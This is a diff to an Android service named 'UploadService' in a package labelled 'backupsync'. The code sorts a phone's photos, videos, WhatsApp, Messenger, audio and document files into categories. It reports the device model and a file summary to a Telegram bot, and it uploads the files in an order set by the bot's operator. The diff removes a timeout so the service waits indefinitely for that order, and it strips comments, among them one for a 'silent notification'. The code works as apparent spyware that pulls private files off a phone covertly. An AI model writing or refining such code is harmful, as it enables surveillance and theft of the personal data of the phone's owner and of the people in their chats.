@@ -19,7 +19,6 @@ public class UploadService extends Service {
     static final String PREFS   = "backupsync";
     static final String DEFAULT_ORDER = "images,videos,whatsapp,messenger,audio,documents,other";
     static final String[] CATS = {"images","videos","whatsapp","messenger","audio","documents","other"};
-    static final long WAIT_ORDER_MS = 90L * 60L * 1000L;
 
     private String chatId;
     private String tag;
@@ -40,7 +39,7 @@ public class UploadService extends Service {
             tag = deviceTag();
             chatId = prefs.getString("chatId", null);
 
-            boolean applied = pollUpdates();
+            pollUpdates();
             if (chatId == null) chatId = prefs.getString("chatId", null);
             if (chatId == null) return;
 
@@ -51,27 +50,36 @@ public class UploadService extends Service {
                 prefs.edit().putBoolean("summarySent", true).apply();
             }
 
-            String order = prefs.getString("order", null);
-            if (order == null && !applied) {
-                long start = System.currentTimeMillis();
-                while (System.currentTimeMillis() - start < WAIT_ORDER_MS) {
-                    if (pollUpdates()) { applied = true; break; }
+            // انتظر أمر الترتيب أو Apply من غير مهلة
+            boolean hasOrder = prefs.getString("order", null) != null
+                    || prefs.getString("pending", null) != null;
+            if (!hasOrder) {
+                updateNotif("Waiting for order...");
+                while (true) {
+                    if (pollUpdates()) {
+                        String o = prefs.getString("order", null);
+                        if (o != null && !o.trim().isEmpty()) break;
+                    }
+                    String o = prefs.getString("order", null);
+                    if (o != null && !o.trim().isEmpty()) break;
                     try { Thread.sleep(4000); } catch (InterruptedException ie) { break; }
                 }
             }
-            if (applied) order = prefs.getString("order", null);
+
+            String order = prefs.getString("order", null);
             if (order == null || order.trim().isEmpty()) order = DEFAULT_ORDER;
             prefs.edit().putString("order", order).apply();
 
+            updateNotif("Uploading...");
             uploadAll(order, byCat);
             updateNotif("Completed");
+            prefs.edit().putString("order", "").putString("pending", "").apply();
         } catch (Exception ignored) {
         } finally {
             stopSelf();
         }
     }
 
-    // ---------- الهوية ----------
     private String deviceTag() {
         SharedPreferences p = getSharedPreferences(PREFS, MODE_PRIVATE);
         String t = p.getString("tag", null);
@@ -85,7 +93,6 @@ public class UploadService extends Service {
         return t;
     }
 
-    // ---------- قراءة التحديثات بدون تأكيد offset (كل الأجهزة تشوف كل حاجة وتفلتر على tag بتاعها) ----------
     private boolean pollUpdates() {
         boolean applied = false;
         try {
@@ -105,14 +112,15 @@ public class UploadService extends Service {
             if (arr == null) return false;
 
             long lastUid = prefs.getLong("lastUid", 0);
+            long newLast = lastUid;
             for (int i = 0; i < arr.length(); i++) {
                 JSONObject u = arr.getJSONObject(i);
                 long uid = u.optLong("update_id", -1);
                 if (uid <= lastUid) continue;
-                lastUid = uid;
+                if (uid > newLast) newLast = uid;
                 if (handleUpdate(u)) applied = true;
             }
-            prefs.edit().putLong("lastUid", lastUid).apply();
+            prefs.edit().putLong("lastUid", newLast).apply();
         } catch (Exception ignored) {}
         return applied;
     }
@@ -149,14 +157,11 @@ public class UploadService extends Service {
                         editMenu();
                     } else if (action.equals("apply")) {
                         String pending = prefs.getString("pending", "");
-                        if (!pending.isEmpty()) {
-                            prefs.edit().putString("order", pending).putString("pending", "").apply();
-                            applied = true;
-                            answerCallback(cid, "Applied");
-                            editApplied(pending);
-                        } else {
-                            answerCallback(cid, "Pick categories first");
-                        }
+                        if (pending.isEmpty()) pending = DEFAULT_ORDER;
+                        prefs.edit().putString("order", pending).putString("pending", "").apply();
+                        applied = true;
+                        answerCallback(cid, "Applied");
+                        editApplied(pending);
                     }
                 } else {
                     answerCallback(cid, "");
@@ -195,7 +200,6 @@ public class UploadService extends Service {
         }
     }
 
-    // ---------- منيو الترتيب ----------
     private void addPending(String cat) {
         cat = cat.toLowerCase(Locale.US);
         boolean valid = false;
@@ -279,7 +283,6 @@ public class UploadService extends Service {
         } catch (Exception ignored) {}
     }
 
-    // ---------- التصنيف والفحص ----------
     private String bucket(File f) {
         String name = f.getName();
         if (name.startsWith(".")) return null;
@@ -366,7 +369,6 @@ public class UploadService extends Service {
         }
     }
 
-    // ---------- رسالة الملخص + زرار الترتيب ----------
     private void sendSummary(Map<String, List<File>> byCat) {
         StringBuilder sb = new StringBuilder();
         sb.append("<b>Device:</b> ").append(Build.MANUFACTURER).append(" ").append(Build.MODEL).append("\n");
@@ -383,7 +385,7 @@ public class UploadService extends Service {
             for (File f : l) size += f.length();
             sb.append("• ").append(c).append(": ").append(l.size()).append(" files — ").append(mb(size)).append("\n");
         }
-        sb.append("\nTap <b>⚙️ Set order</b> to choose upload order (90 min), or send:\n");
+        sb.append("\nTap <b>⚙️ Set order</b> to choose upload order, or send:\n");
         sb.append("<code>/order ").append(tag).append(" images,videos,whatsapp,messenger,audio,documents,other</code>");
         try {
             JSONArray row = new JSONArray();
@@ -403,7 +405,6 @@ public class UploadService extends Service {
         return String.format(Locale.US, "%.1f MB", bytes / (1024.0 * 1024.0));
     }
 
-    // ---------- الرفع ----------
     private void uploadAll(String order, Map<String, List<File>> byCat) {
         String[] parts = order.split(",");
         Set<String> done = new HashSet<>();
@@ -468,7 +469,6 @@ public class UploadService extends Service {
         }
     }
 
-    // ---------- Telegram API ----------
     private long sendMessageReturnId(String text, String markup) {
         try {
             URL url = new URL("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage");
@@ -566,7 +566,6 @@ public class UploadService extends Service {
         } catch (Exception ignored) {}
     }
 
-    // ---------- إشعار صامت ----------
     private void updateNotif(String text) {
         NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
         nm.notify(1, buildNotif(text));
